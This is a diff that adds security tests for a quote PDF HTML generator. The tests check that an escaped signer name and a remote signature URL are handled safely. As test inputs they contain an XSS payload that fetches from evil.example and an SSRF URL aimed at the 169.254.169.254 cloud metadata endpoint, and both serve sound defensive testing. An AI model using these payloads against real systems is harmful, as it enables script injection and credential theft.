@@ -147,4 +147,39 @@ describe("generateQuotePdfHtml print-format template", () => {
     expect(html).toContain("10,000.00");
     expect(html).not.toMatch(/toLocaleString\(\)\.00/);
   });
+
+  it("embeds safe signature data URLs and escapes signedByName", () => {
+    const sig =
+      "data:image/jpeg;base64,/9j/4AAQSkZJRgABAQAAAQABAAD/2wBDAP//////////////////////////////////////////////////////////////////////////////////////2wBDAf//////////////////////////////////////////////////////////////////////////////////////wAARCAABAAEDASIAAhEBAxEB/8QAFQABAQAAAAAAAAAAAAAAAAAAAAn/xAAUEAEAAAAAAAAAAAAAAAAAAAAA/8QAFQEBAQAAAAAAAAAAAAAAAAAAAAX/xAAUEQEAAAAAAAAAAAAAAAAAAAAA/9oADAMBAAIQAxAAAAGfAP/EABQQAQAAAAAAAAAAAAAAAAAAAAD/2gAIAQEAAQUCf//EABQRAQAAAAAAAAAAAAAAAAAAAAD/2gAIAQMBAT8Bf//EABQRAQAAAAAAAAAAAAAAAAAAAAD/2gAIAQIBAT8Bf//Z";
+    const signed = {
+      ...quote,
+      signedByName: `<img src=x onerror=fetch('https://evil.example/')>`,
+      signedAt: new Date("2026-12-01T00:00:00Z"),
+    };
+    const html = generateQuotePdfHtml(
+      signed,
+      "專業產品攝影服務。",
+      labels,
+      "QUOTATION",
+      sig
+    );
+    expect(html).toContain(`src="${sig}"`);
+    expect(html).toContain(
+      "&lt;img src=x onerror=fetch('https://evil.example/')&gt;"
+    );
+    expect(html).not.toContain("<img src=x onerror=");
+  });
+
+  it("omits remote signature URLs that would SSRF Chromium", () => {
+    const signed = { ...quote, signedByName: "Alice", signedAt: new Date() };
+    const html = generateQuotePdfHtml(
+      signed,
+      "專業產品攝影服務。",
+      labels,
+      "QUOTATION",
+      "http://169.254.169.254/latest/meta-data/"
+    );
+    expect(html).not.toContain("169.254.169.254");
+    expect(html).not.toContain("CLIENT SIGNATURE");
+  });
 });
